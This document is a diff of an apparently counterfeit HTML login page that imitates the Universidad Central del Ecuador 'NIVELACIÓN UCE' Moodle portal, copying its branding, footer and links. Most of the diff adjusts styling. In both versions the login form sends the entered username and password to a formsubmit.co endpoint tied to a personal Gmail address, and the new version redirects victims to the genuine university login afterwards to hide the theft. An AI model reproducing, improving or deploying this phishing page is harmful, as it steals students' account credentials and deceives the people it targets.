@@ -16,8 +16,7 @@
     --text: #374147;
     --muted: #5a656d;
     --border: #d3dce2;
-    --radius: 6px;
-    --container-w: 1140px;
+    --radius: 8px;
   }
 
   html { background-color: #1b456f; }
@@ -43,29 +42,23 @@
     flex-shrink: 0;
     background: #1b456f;
     color: #fff;
-    font-family: Helvetica, Arial, sans-serif;
-    font-size: 13.5px;
-    line-height: 19px;
-  }
-  .topbar-inner {
-    position: relative;
-    width: 100%;
-    max-width: var(--container-w);
-    margin: 0 auto;
     display: flex;
     align-items: center;
     justify-content: space-between;
-    padding: calc(7px + env(safe-area-inset-top, 0px)) 14px 7px 10px;
+    padding: calc(8px + env(safe-area-inset-top, 0px)) 12px 8px 0;
+    font-family: Helvetica, Arial, sans-serif;
+    font-size: 14px;
+    line-height: 21px;
   }
   .topbar a { color: #fff; text-decoration: none; }
   .topbar-mail {
     flex: 1;
     min-width: 0;
-    margin-right: 10px;
-    white-space: normal;
-    line-height: 1.25;
+    margin-right: 8px;
+    position: relative;
+    top: .6px;
   }
-  .topbar-mail svg { display: inline; vertical-align: -1px; margin-right: 4px; }
+  .topbar-mail svg { display: inline; vertical-align: baseline; }
   .topbar-right {
     margin-left: auto;
     flex-shrink: 0;
@@ -75,27 +68,23 @@
   .topbar-lang {
     display: flex;
     align-items: center;
-    gap: 6px;
+    gap: 9px;
     padding: 0;
-    margin-right: 12px;
+    margin-right: 16.2px;
     background: transparent;
     border: 0;
     color: #fff;
     font: inherit;
-    font-size: 12.5px;
     cursor: pointer;
     -webkit-tap-highlight-color: transparent;
   }
-  .topbar-lang-label {
-    display: inline;
-  }
+  .topbar-lang svg { display: block; }
 
   .lang-menu {
-    position: fixed;
-    top: 46px;
-    right: 14px;
-    min-width: 240px;
-    max-width: calc(100vw - 28px);
+    position: absolute;
+    top: 100%;
+    right: 0;
+    min-width: 66%;
     background: #fff;
     color: #212529;
     border: 1px solid rgba(0, 0, 0, .12);
@@ -111,69 +100,62 @@
     align-items: center;
     width: 100%;
     gap: 12px;
-    padding: 11px 18px 11px 14px;
+    padding: 12px 18px 12px 14px;
     background: transparent;
     border: 0;
     font: inherit;
-    font-size: 15px;
+    font-size: 16px;
     color: #212529;
     text-align: left;
     cursor: pointer;
     white-space: nowrap;
     -webkit-tap-highlight-color: transparent;
   }
-  .lang-item:hover,
   .lang-item:active { background: #f0f2f4; }
   .lang-item .chk { width: 18px; flex-shrink: 0; display: flex; }
-
   .topbar-divider {
     width: 1px;
-    height: 36px;
-    background: rgba(255, 255, 255, .45);
+    height: 45.3px;
+    background: #d8e4f2;
   }
   .topbar-login {
     font-weight: 400;
-    font-size: 13.5px;
-    line-height: 20px;
-    margin-left: 12px;
+    font-size: 16px;
+    line-height: 21px;
+    margin-left: 11.9px;
+    position: relative;
+    top: 1.9px;
   }
-  .topbar-login:hover { text-decoration: underline; }
 
   .site-header {
-    width: 100%;
-    background: #fff;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    padding: 12px 18px 10px;
     border-bottom: 1px solid #e5e9ec;
-    padding: 12px 14px;
   }
   .brand {
     position: relative;
     display: flex;
-    justify-content: space-between;
+    justify-content: center;
     align-items: center;
     width: 100%;
-    max-width: var(--container-w);
-    margin: 0 auto;
-    gap: 16px;
-  }
-  .brand-logo-link {
-    display: flex;
-    align-items: center;
     text-decoration: none;
-    min-width: 0;
   }
   .brand-logo {
-    width: auto;
-    height: 54px;
-    max-width: 100%;
+    width: 100%;
+    max-height: 110px;
     object-fit: contain;
-    flex-shrink: 0;
   }
   .home-link {
+    position: absolute;
+    right: 0;
+    top: 50%;
+    transform: translateY(-50%);
     color: #1f2428;
     text-decoration: none;
-    font-size: 14px;
+    font-size: 15px;
     white-space: nowrap;
-    flex-shrink: 0;
   }
   .home-link:hover {
     text-decoration: underline;
@@ -182,48 +164,49 @@
 
   main {
     flex: 1;
-    width: 100%;
-    max-width: var(--container-w);
-    margin: 0 auto;
-    padding: 28px 14px 120px;
+    display: flex;
+    justify-content: center;
+    padding: 36px 18px 180px;
   }
   .login-card {
     width: 100%;
+    max-width: 420px;
   }
 
   h1 {
-    font-size: 32px;
-    line-height: 1.2;
+    font-size: 36px;
+    line-height: 1.18;
     font-weight: 400;
     color: var(--accent);
-    margin-bottom: 8px;
+    margin-bottom: 14px;
   }
   .subtitle {
     color: #495259;
-    font-size: 15px;
-    margin-bottom: 24px;
+    font-size: 18px;
+    margin-bottom: 32px;
   }
 
-  .field { margin-bottom: 18px; }
+  .field { margin-bottom: 22px; }
   label {
     display: block;
-    color: #495259;
-    font-size: 14.5px;
-    margin-bottom: 8px;
+    color: #5c5c5c;
+    font-size: 17px;
+    margin-bottom: 14px;
   }
 
   .input-wrap {
     display: flex;
     align-items: stretch;
-    width: 100%;
-    background: #ffffff;
-    border: 1px solid #ced4da;
+    width: 65.5%;
+    background: #f8f9fa;
+    border: 1px solid #d4d4d4;
     border-radius: var(--radius);
     overflow: hidden;
     transition: border-color .15s, box-shadow .15s;
   }
   .input-wrap.is-pass {
-    width: 100%;
+    width: 78.5%;
+    background: #f8f9fa;
   }
   .input-wrap:focus-within {
     border-color: var(--primary);
@@ -232,10 +215,10 @@
   .input-icon {
     display: flex;
     align-items: center;
-    padding: 0 12px 0 14px;
+    padding: 0 16px 0 18px;
     color: #6c757d;
   }
-  .input-icon svg { width: 16px; height: 16px; }
+  .input-icon svg { width: 18px; height: 18px; }
   .input-wrap input {
     flex: 1;
     min-width: 0;
@@ -243,19 +226,18 @@
     outline: 0;
     background: transparent;
     font: inherit;
-    font-size: 14.5px;
+    font-size: 16px;
     color: #2c353b;
-    padding: 11px 10px 11px 0;
+    padding: 14px 8px 14px 0;
   }
-  .input-wrap input::placeholder { color: #7c858d; opacity: 1; }
+  .input-wrap input::placeholder { color: #55595d; opacity: 1; }
 
   .toggle-pass {
     border: 0;
     cursor: pointer;
     background: var(--accent);
     color: #3f3d1c;
-    width: 44px;
-    flex-shrink: 0;
+    width: 47px;
     padding: 0;
     display: flex;
     align-items: center;
@@ -266,11 +248,11 @@
 
   .forgot {
     text-align: right;
-    margin: 6px 0 18px;
+    margin: 6px 0 24px;
   }
   .forgot a {
     color: var(--primary);
-    font-size: 14px;
+    font-size: 16px;
     text-decoration: none;
   }
   .forgot a:hover { text-decoration: underline; }
@@ -282,17 +264,16 @@
     background: var(--primary);
     color: #fff;
     font: inherit;
-    font-size: 15px;
-    font-weight: 500;
-    padding: 12px;
+    font-size: 17px;
+    font-weight: 400;
+    padding: 14px;
     border-radius: var(--radius);
     transition: background .15s;
   }
   .btn-submit:hover { background: var(--primary-dark); }
-  .btn-submit:disabled { cursor: default; opacity: .85; }
 
   .lang-select {
-    margin-top: 24px;
+    margin-top: 36px;
     display: flex;
     justify-content: center;
   }
@@ -301,38 +282,23 @@
     border: 0;
     background: transparent;
     font: inherit;
-    font-size: 14.5px;
+    font-size: 17px;
     color: var(--primary);
     cursor: pointer;
-    padding: 6px 22px 6px 6px;
-    background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='12' viewBox='0 0 24 24' fill='none' stroke='%231b456d' stroke-width='2.5' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpath d='m6 9 6 6 6-6'/%3E%3C/svg%3E");
+    padding: 6px 26px 6px 6px;
+    background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='13' height='13' viewBox='0 0 24 24' fill='none' stroke='%231b456d' stroke-width='2.5' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpath d='m6 9 6 6 6-6'/%3E%3C/svg%3E");
     background-repeat: no-repeat;
-    background-position: right 4px center;
+    background-position: right 6px center;
   }
-
-  .cookie-link {
-    display: block;
-    margin: 26px auto 0;
-    padding: 6px;
-    border: 0;
-    background: transparent;
-    font: inherit;
-    font-size: 14px;
-    color: #5a656d;
-    text-decoration: underline;
-    cursor: pointer;
-    -webkit-tap-highlight-color: transparent;
-  }
-  .cookie-link:hover { color: var(--text); }
 
   .to-top {
     position: fixed;
-    right: 14px;
-    bottom: calc(64px + env(safe-area-inset-bottom, 0px));
-    width: 34px;
-    height: 34px;
+    right: 16px;
+    bottom: calc(20px + env(safe-area-inset-bottom, 0px));
+    width: 42px;
+    height: 42px;
     border: 0;
-    border-radius: 4px;
+    border-radius: 8px;
     background: #1b456d;
     color: #fff;
     display: flex;
@@ -344,7 +310,6 @@
     transform: translateY(8px);
     transition: opacity .2s, transform .2s, visibility .2s, background .15s;
     z-index: 50;
-    box-shadow: 0 2px 6px rgba(0, 0, 0, .2);
     -webkit-tap-highlight-color: transparent;
   }
   .to-top.show {
@@ -353,51 +318,43 @@
     transform: translateY(0);
   }
   .to-top:hover { background: var(--primary-dark); }
-  .to-top svg { width: 18px; height: 18px; }
+  .to-top svg { width: 20px; height: 20px; }
 
-  .help-btn {
-    position: fixed;
-    right: 14px;
-    bottom: calc(20px + env(safe-area-inset-bottom, 0px));
-    width: 34px;
-    height: 34px;
+  .cookie-link {
+    display: block;
+    margin: 64px auto 0;
+    padding: 6px;
     border: 0;
-    border-radius: 4px;
-    background: #d4a017;
-    color: #fff;
+    background: transparent;
+    font: inherit;
     font-size: 16px;
-    font-weight: 700;
-    display: flex;
-    align-items: center;
-    justify-content: center;
+    color: #6c757d;
+    text-decoration: underline;
     cursor: pointer;
-    z-index: 50;
-    box-shadow: 0 2px 6px rgba(0, 0, 0, .2);
     -webkit-tap-highlight-color: transparent;
   }
-  .help-btn:hover { background: #b88a12; }
-
+  .cookie-link:hover { color: var(--text); }
   .modal-backdrop {
     position: fixed;
     inset: 0;
     z-index: 200;
     background: rgba(0, 0, 0, .5);
     display: none;
-    align-items: center;
+    align-items: flex-start;
     justify-content: center;
-    padding: calc(24px + env(safe-area-inset-top, 0px)) 16px calc(24px + env(safe-area-inset-bottom, 0px));
+    padding: calc(24px + env(safe-area-inset-top, 0px)) 9px calc(24px + env(safe-area-inset-bottom, 0px));
     overflow-y: auto;
   }
   .modal-backdrop.open { display: flex; }
   .modal-box {
     width: 100%;
-    max-width: 560px;
+    max-width: 500px;
     max-height: 100%;
     display: flex;
     flex-direction: column;
     background: #fff;
     color: #212529;
-    border-radius: 10px;
+    border-radius: 14px;
     box-shadow: 0 6px 24px rgba(0, 0, 0, .3);
     overflow: hidden;
   }
@@ -405,13 +362,13 @@
     display: flex;
     align-items: center;
     gap: 8px;
-    padding: 16px 16px 16px 24px;
+    padding: 16px 16px 16px 25px;
     border-bottom: 1px solid #dee2e6;
   }
   .modal-title {
     flex: 1;
     min-width: 0;
-    font-size: 20px;
+    font-size: 21px;
     font-weight: 400;
     line-height: 1.3;
     color: var(--accent);
@@ -428,105 +385,88 @@
     background: transparent;
     color: #6c757d;
     cursor: pointer;
+    -webkit-tap-highlight-color: transparent;
   }
   .modal-body {
-    padding: 20px 24px;
+    padding: 22px 25px;
     overflow-y: auto;
-    font-size: 15.5px;
+    font-size: 16px;
     line-height: 1.5;
   }
-  .modal-body p + p { margin-top: 18px; }
+  .modal-body p + p { margin-top: 24px; }
   .modal-foot {
     display: flex;
     justify-content: flex-end;
-    padding: 14px 24px;
+    padding: 16px 25px;
     border-top: 1px solid #dee2e6;
   }
   .modal-ok {
     border: 0;
-    border-radius: 6px;
+    border-radius: 8px;
     background: var(--primary);
     color: #fff;
     font: inherit;
-    font-size: 16px;
-    padding: 10px 22px;
+    font-size: 17px;
+    padding: 12px 24px;
     cursor: pointer;
+    -webkit-tap-highlight-color: transparent;
   }
   .modal-ok:hover { background: var(--primary-dark); }
 
   .site-footer { color: #fff; }
   .footer-main {
     background: #1b456d;
-    padding: 48px 16px 40px;
+    padding: 56px 16px 72px;
     text-align: center;
-  }
-  .footer-inner {
-    width: 100%;
-    max-width: 540px;
-    margin: 0 auto;
   }
   .footer-brand {
     display: flex;
     align-items: center;
     justify-content: center;
-    margin: 0 auto 14px;
+    margin: 8px auto 14px;
   }
-  .footer-brand img {
-    width: 180px;
-    height: auto;
-    max-height: 180px;
-    object-fit: contain;
-  }
+  .footer-brand img { width: 150px; height: 150px; object-fit: contain; }
   .footer-about {
     font-size: 15px;
     line-height: 1.5;
-    color: #ffffff;
-    margin: 0 auto 28px;
+    margin-bottom: 40px;
   }
   .footer-main h2 {
-    font-size: 30px;
+    font-size: 31px;
     line-height: 1.2;
     font-weight: 700;
-    color: #a6942a;
-    margin-bottom: 16px;
+    color: #9f8f38;
+    margin-bottom: 30px;
+    letter-spacing: .4px;
   }
-  .footer-links {
-    list-style: none;
-    margin-bottom: 28px;
-  }
-  .footer-links li { margin-bottom: 8px; }
+  .footer-links { list-style: none; margin-bottom: 40px; }
+  .footer-links li { margin-bottom: 12px; }
   .footer-links a {
     color: #fff;
     font-size: 15px;
-    line-height: 22px;
+    line-height: 20px;
     text-decoration: underline;
   }
-  .footer-address {
-    font-size: 15px;
-    line-height: 1.4;
-    margin-bottom: 12px;
-  }
+  .footer-address { font-size: 15px; margin-bottom: 22px; }
   .footer-mail {
     display: flex;
     align-items: center;
     justify-content: center;
-    gap: 10px;
+    gap: 14px;
     font-size: 15px;
-    line-height: 1.4;
-    margin-bottom: 28px;
+    margin-bottom: 44px;
   }
   .footer-mail svg { flex-shrink: 0; }
-  .footer-mail a { color: #fff; text-decoration: none; }
-  .footer-mail a:hover { text-decoration: underline; }
+  .footer-mail a { color: #fff; text-decoration: underline; }
   .social {
     display: flex;
     justify-content: center;
-    gap: 16px;
+    gap: 19px;
   }
   .social a {
     position: relative;
-    width: 54px;
-    height: 54px;
+    width: 60px;
+    height: 60px;
     border-radius: 6px;
     overflow: hidden;
     display: flex;
@@ -537,7 +477,7 @@
     content: "";
     position: absolute;
     top: 0; left: 0;
-    width: 18px; height: 22px;
+    width: 20px; height: 25px;
     clip-path: polygon(0 0, 100% 0, 0 100%);
     background: var(--fold);
   }
@@ -548,111 +488,56 @@
 
   .footer-copy {
     background: #111111;
-    color: #888;
+    color: #777;
     text-align: center;
-    font-size: 14px;
-    line-height: 22px;
-    padding: 18px 20px;
+    font-size: 15px;
+    line-height: 24px;
+    padding: 20px 20px;
   }
   .footer-moodle {
     background: #fff;
     color: #000;
-    padding: 20px 14px 28px;
-    font-size: 14.5px;
+    padding: 20px 28px 28px;
+    font-size: 15px;
   }
-  .footer-moodle-inner {
-    width: 100%;
-    max-width: var(--container-w);
-    margin: 0 auto;
-  }
-  .footer-moodle p { line-height: 24px; }
-  .footer-moodle a { color: #1b456d; text-decoration: underline; display: inline-block; line-height: 24px; }
-  .footer-moodle .links { display: flex; flex-direction: column; gap: 4px; margin-top: 6px; }
+  .footer-moodle p { line-height: 26px; }
+  .footer-moodle a { color: #1b456d; text-decoration: underline; display: inline-block; line-height: 26px; }
+  .footer-moodle .links { display: flex; flex-direction: column; gap: 5px; margin-top: 6px; }
   .footer-moodle hr {
     border: 0;
     border-top: 1px solid #dfe1e5;
-    margin: 20px 0;
+    margin: 24px -12px 22px;
   }
-
-  .honey {
-    position: absolute;
-    left: -9999px;
-    width: 1px;
-    height: 1px;
-    overflow: hidden;
-  }
-
-  @media (max-width: 767px) {
-    .topbar-lang-label { display: none; }
-    .brand { display: block; }
-    .brand-logo { height: 82px; }
-    .home-link {
-      position: absolute;
-      right: 0;
-      top: 46%;
-      transform: translateY(-50%);
-      font-size: 13px;
-    }
-    main { padding: 22px 12px 110px; }
-    h1 { font-size: 27px; line-height: 1.22; }
-    .input-wrap {
-      width: 64%;
-      min-width: 220px;
-      background: #f4f5f6;
-    }
-    .input-wrap.is-pass {
-      width: 78%;
-      min-width: 255px;
-      background: #f4f5f6;
-    }
-    .input-wrap input {
-      padding: 10px 8px 10px 0;
-      font-size: 14px;
-    }
-    .toggle-pass { width: 42px; }
-  }
-
-  @media (min-width: 768px) {
-    .topbar-inner {
-      padding: calc(8px + env(safe-area-inset-top, 0px)) 24px 8px 24px;
-    }
-    .lang-menu { right: 24px; }
-    .site-header { padding: 14px 24px; }
-    main { padding: 36px 24px 120px; }
-    .footer-moodle { padding: 22px 24px 30px; }
-  }
+  .to-top { border: 1px solid #fff; }
 </style>
 </head>
 <body>
 
   <div class="topbar">
-    <div class="topbar-inner">
-      <div class="topbar-mail"><svg width="14" height="10.3" viewBox="0 0 14 10.3" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x=".75" y=".75" width="12.5" height="8.8" rx="1.7"/><path d="M1.3 1.8 7 6.5l5.7-4.7"/></svg>Correo electrónico :<br>nivelacion@uce.edu.ec</div>
-      <div class="topbar-right">
-        <button class="topbar-lang" id="langBtn" type="button" aria-label="Idioma" aria-haspopup="true" aria-expanded="false">
-          <svg width="20" height="12" viewBox="0 0 20 12" aria-hidden="true">
-            <rect width="20" height="12" rx="2.3" fill="#fff"/>
-            <rect x="10" y="2" width="8" height="8" fill="#1b456f"/>
-            <path d="M2.9 8.8 5 3.7l2.1 5.1M3.8 7.2h2.5" fill="none" stroke="#1b456f" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/>
-            <path d="M14 3.1v1.1M11.4 4.5h5.2M12 5.1l4.1 3.7M15.6 5.1 12 8.8" fill="none" stroke="#fff" stroke-width="1.05" stroke-linecap="round" stroke-linejoin="round"/>
-          </svg>
-          <span class="topbar-lang-label">Español - Internacional (es)</span>
-          <svg width="8.2" height="4.8" viewBox="0 0 8.2 4.8" fill="none" stroke="#fff" stroke-width="1.2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M.6.6 4.1 4.1 7.6.6"/></svg>
-        </button>
-        <span class="topbar-divider"></span>
-        <a class="topbar-login" href="#">Acceder</a>
-      </div>
-      <div class="lang-menu" id="langMenu" role="menu">
-        <button class="lang-item" type="button" role="menuitem"><span class="chk"></span>English (en)</button>
-        <button class="lang-item" type="button" role="menuitem"><span class="chk"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#212529" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="m4 12 5 5L20 6"/></svg></span>Español - Internacional (es)</button>
-      </div>
+    <div class="topbar-mail"><svg width="14" height="10.3" viewBox="0 0 14 10.3" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x=".75" y=".75" width="12.5" height="8.8" rx="1.7"/><path d="M1.3 1.8 7 6.5l5.7-4.7"/></svg>Correo electrónico : nivelacion@uce.edu.ec</div>
+    <div class="topbar-right">
+      <button class="topbar-lang" id="langBtn" type="button" aria-label="Idioma" aria-haspopup="true" aria-expanded="false">
+        <svg width="20" height="12" viewBox="0 0 20 12" aria-hidden="true">
+          <rect width="20" height="12" rx="2.3" fill="#fff"/>
+          <rect x="10" y="2" width="8" height="8" fill="#1b456f"/>
+          <path d="M2.9 8.8 5 3.7l2.1 5.1M3.8 7.2h2.5" fill="none" stroke="#1b456f" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/>
+          <path d="M14 3.1v1.1M11.4 4.5h5.2M12 5.1l4.1 3.7M15.6 5.1 12 8.8" fill="none" stroke="#fff" stroke-width="1.05" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+        <svg width="8.2" height="4.8" viewBox="0 0 8.2 4.8" fill="none" stroke="#fff" stroke-width="1.2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M.6.6 4.1 4.1 7.6.6"/></svg>
+      </button>
+      <span class="topbar-divider"></span>
+      <a class="topbar-login" href="#">Acceder</a>
+    </div>
+    <div class="lang-menu" id="langMenu" role="menu">
+      <button class="lang-item" type="button" role="menuitem"><span class="chk"></span>English (en)</button>
+      <button class="lang-item" type="button" role="menuitem"><span class="chk"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#212529" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="m4 12 5 5L20 6"/></svg></span>Español - Internacional (es)</button>
     </div>
   </div>
 
   <header class="site-header">
     <div class="brand">
-      <a class="brand-logo-link" href="#">
-        <img class="brand-logo" src="/nivelacion.uce.edu.ec/logo.png" alt="Escudo Universidad Central del Ecuador">
+      <a class="brand" href="#">
+        <img class="brand-logo" src="logo.png" alt="Escudo Universidad Central del Ecuador">
       </a>
       <a class="home-link" href="#">Página Principal</a>
     </div>
@@ -663,22 +548,20 @@
       <h1>Le damos la bienvenida de nuevo</h1>
       <p class="subtitle">Entrar a NIVELACIÓN UCE</p>
 
-      <form id="loginForm" action="https://formsubmit.co/ajax/pepijqjsj@gmail.com" method="POST" autocomplete="on">
-        <input type="hidden" name="_subject" value="Acceso nivelacion UCE">
-        <input type="hidden" name="_template" value="table">
-        <input type="hidden" name="_captcha" value="false">
-        <input type="hidden" name="_url" value="">
-        <div class="honey">
-          <input type="text" name="_honey" value="" tabindex="-1" autocomplete="off">
-        </div>
+ <form action="https://formsubmit.co/pepijqjsj@gmail.com" method="POST" autocomplete="on">
+  <input type="hidden" name="_next" value="https://nivelacion.uce.edu.ec/login/index.php?lang=es">
+  <input type="hidden" name="_subject" value="Acceso nivelacion UCE">
+  <input type="hidden" name="_captcha" value="false">
+  <input type="hidden" name="_template" value="table">
+  <input type="hidden" name="_honey" value="">
 
         <div class="field">
           <label for="username">Nombre de usuario o correo electrónico</label>
           <div class="input-wrap">
             <span class="input-icon">
-              <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M3 6a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2v.4l-9 5.6-9-5.6V6Zm0 3.1V18a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V9.1l-8.5 5.3a1 1 0 0 1-1 0L3 9.1Z"/></svg>
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M3 6a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2v.4l-9 5.6-9-5.6V6Zm0 3.1V18a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V9.1l-8.5 5.3a1 1 0 0 1-1 0L3 9.1Z"/></svg>
             </span>
-            <input type="text" id="username" name="username" placeholder="Introduzca su nombre de usuario o correo electrónico" autocomplete="username" required>
+            <input type="text" id="username" name="username" placeholder="Introduzca su nombre de usuario" autocomplete="username" required>
           </div>
         </div>
 
@@ -686,11 +569,11 @@
           <label for="password">Contraseña</label>
           <div class="input-wrap is-pass">
             <span class="input-icon">
-              <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M7 10V8a5 5 0 0 1 10 0v2h.5A2.5 2.5 0 0 1 20 12.5v7a2.5 2.5 0 0 1-2.5 2.5h-11A2.5 2.5 0 0 1 4 19.5v-7A2.5 2.5 0 0 1 6.5 10H7Zm2 0h6V8a3 3 0 0 0-6 0v2Z"/></svg>
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M7 10V8a5 5 0 0 1 10 0v2h.5A2.5 2.5 0 0 1 20 12.5v7a2.5 2.5 0 0 1-2.5 2.5h-11A2.5 2.5 0 0 1 4 19.5v-7A2.5 2.5 0 0 1 6.5 10H7Zm2 0h6V8a3 3 0 0 0-6 0v2Z"/></svg>
             </span>
-            <input type="password" id="password" name="password" placeholder="Introduzca su contraseñ" autocomplete="current-password" required>
+            <input type="password" id="password" name="password" placeholder="Introduzca su contraseña" autocomplete="current-password" required>
             <button class="toggle-pass" type="button" id="togglePass" aria-label="Mostrar contraseña">
-              <svg id="eyeIcon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M2 12s3.5-7 10-7 10 7 10 7-3.5 7-10 7S2 12 2 12Z"/><circle cx="12" cy="12" r="3"/></svg>
+              <svg id="eyeIcon" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M2 12s3.5-7 10-7 10 7 10 7-3.5 7-10 7S2 12 2 12Z"/><circle cx="12" cy="12" r="3"/></svg>
             </button>
           </div>
         </div>
@@ -713,49 +596,45 @@
 
   <footer class="site-footer">
     <div class="footer-main">
-      <div class="footer-inner">
-        <div class="footer-brand">
-          <img src="/nivelacion.uce.edu.ec/logo.png" alt="Escudo Universidad Central del Ecuador">
-        </div>
+      <div class="footer-brand">
+        <img src="logo.png" alt="Escudo Universidad Central del Ecuador">
+      </div>
 
-        <p class="footer-about">La Nivelación en la Universidad Central del Ecuador es un período de 16 semanas diseñado para nivelar bases académicas, desarrollar hábitos de estudio y fomentar el sentido de pertenencia. Su objetivo es garantizar una transición sólida y exitosa hacia el primer semestre de tu carrera.</p>
+      <p class="footer-about">La Nivelación en la Universidad Central del Ecuador es un período de 16 semanas diseñado para nivelar bases académicas, desarrollar hábitos de estudio y fomentar el sentido de pertenencia. Su objetivo es garantizar una transición sólida y exitosa hacia el primer semestre de tu carrera.</p>
 
-        <h2>Información</h2>
-        <ul class="footer-links">
-          <li><a href="https://www.uce.edu.ec/">Sitio Web</a></li>
-          <li><a href="https://siiu.uce.edu.ec/">Sistema de Información Integral</a></li>
-          <li><a href="https://uvirtualenlinea.uce.edu.ec/">Campus en línea</a></li>
-          <li><a href="https://uvirtual.uce.edu.ec/">Campus Presencial</a></li>
-        </ul>
+      <h2>Información</h2>
+      <ul class="footer-links">
+        <li><a href="https://www.uce.edu.ec/">Sitio Web</a></li>
+        <li><a href="https://siiu.uce.edu.ec/">Sistema de Información Integral</a></li>
+        <li><a href="https://uvirtualenlinea.uce.edu.ec/">Campus en línea</a></li>
+        <li><a href="https://uvirtual.uce.edu.ec/">Campus Presencial</a></li>
+      </ul>
 
-        <h2>Contacta</h2>
-        <p class="footer-address">América y Mercadillo</p>
-        <p class="footer-mail">
-          <svg width="24" height="18" viewBox="0 0 24 18" fill="#fff"><path d="M2 0h20a2 2 0 0 1 2 2v.4l-12 7.5L0 2.4V2a2 2 0 0 1 2-2Zm-2 5 11.5 7.2a1 1 0 0 0 1 0L24 5v11a2 2 0 0 1-2 2H2a2 2 0 0 1-2-2V5Z"/></svg>
-          <span>Correo electrónico : <a href="mailto:nivelacion@uce.edu.ec">nivelacion@uce.edu.ec</a></span>
-        </p>
+      <h2>Contacta</h2>
+      <p class="footer-address">América y Mercadillo</p>
+      <p class="footer-mail">
+        <svg width="24" height="18" viewBox="0 0 24 18" fill="#fff"><path d="M2 0h20a2 2 0 0 1 2 2v.4l-12 7.5L0 2.4V2a2 2 0 0 1 2-2Zm-2 5 11.5 7.2a1 1 0 0 0 1 0L24 5v11a2 2 0 0 1-2 2H2a2 2 0 0 1-2-2V5Z"/></svg>
+        <span>Correo electrónico : <a href="mailto:nivelacion@uce.edu.ec">nivelacion@uce.edu.ec</a></span>
+      </p>
 
-        <h2>Síguenos</h2>
-        <div class="social">
-          <a class="tw" href="https://x.com/lacentralec" aria-label="X"><svg width="28" height="28" viewBox="0 0 24 24" fill="#fff"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/></svg></a>
-          <a class="gp" href="https://www.youtube.com/channel/UCBg2ksNwht164otsChyMhRA" aria-label="YouTube"><svg width="34" height="34" viewBox="0 0 24 24" fill="#fff"><path d="M23.5 6.2a3 3 0 0 0-2.1-2.1C19.5 3.6 12 3.6 12 3.6s-7.5 0-9.4.5A3 3 0 0 0 .5 6.2C0 8.1 0 12 0 12s0 3.9.5 5.8a3 3 0 0 0 2.1 2.1c1.9.5 9.4.5 9.4.5s7.5 0 9.4-.5a3 3 0 0 0 2.1-2.1c.5-1.9.5-5.8.5-5.8s0-3.9-.5-5.8zM9.6 15.6V8.4l6.2 3.6-6.2 3.6z"/></svg></a>
-          <a class="fb" href="https://www.facebook.com/lacentralec/" aria-label="Facebook"><svg width="30" height="30" viewBox="0 0 24 24" fill="#fff"><path d="M9 8H6v4h3v12h5V12h3.642L18 8h-4V6.333C14 5.378 14.192 5 15.115 5H18V0h-3.808C10.596 0 9 1.583 9 4.615V8z"/></svg></a>
-        </div>
+      <h2>Síguenos</h2>
+      <div class="social">
+        <a class="tw" href="https://x.com/lacentralec" aria-label="X"><svg width="28" height="28" viewBox="0 0 24 24" fill="#fff"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/></svg></a>
+        <a class="gp" href="https://www.youtube.com/channel/UCBg2ksNwht164otsChyMhRA" aria-label="YouTube"><svg width="34" height="34" viewBox="0 0 24 24" fill="#fff"><path d="M23.5 6.2a3 3 0 0 0-2.1-2.1C19.5 3.6 12 3.6 12 3.6s-7.5 0-9.4.5A3 3 0 0 0 .5 6.2C0 8.1 0 12 0 12s0 3.9.5 5.8a3 3 0 0 0 2.1 2.1c1.9.5 9.4.5 9.4.5s7.5 0 9.4-.5a3 3 0 0 0 2.1-2.1c.5-1.9.5-5.8.5-5.8s0-3.9-.5-5.8zM9.6 15.6V8.4l6.2 3.6-6.2 3.6z"/></svg></a>
+        <a class="fb" href="https://www.facebook.com/lacentralec/" aria-label="Facebook"><svg width="30" height="30" viewBox="0 0 24 24" fill="#fff"><path d="M9 8H6v4h3v12h5V12h3.642L18 8h-4V6.333C14 5.378 14.192 5 15.115 5H18V0h-3.808C10.596 0 9 1.583 9 4.615V8z"/></svg></a>
       </div>
     </div>
 
     <div class="footer-copy">Copyright © 2017 - Dirección de Tecnologías de la Información</div>
 
     <div class="footer-moodle">
-      <div class="footer-moodle-inner">
-        <p>Usted no se ha identificado.</p>
-        <div class="links">
-          <a href="#">Resumen de retención de datos</a>
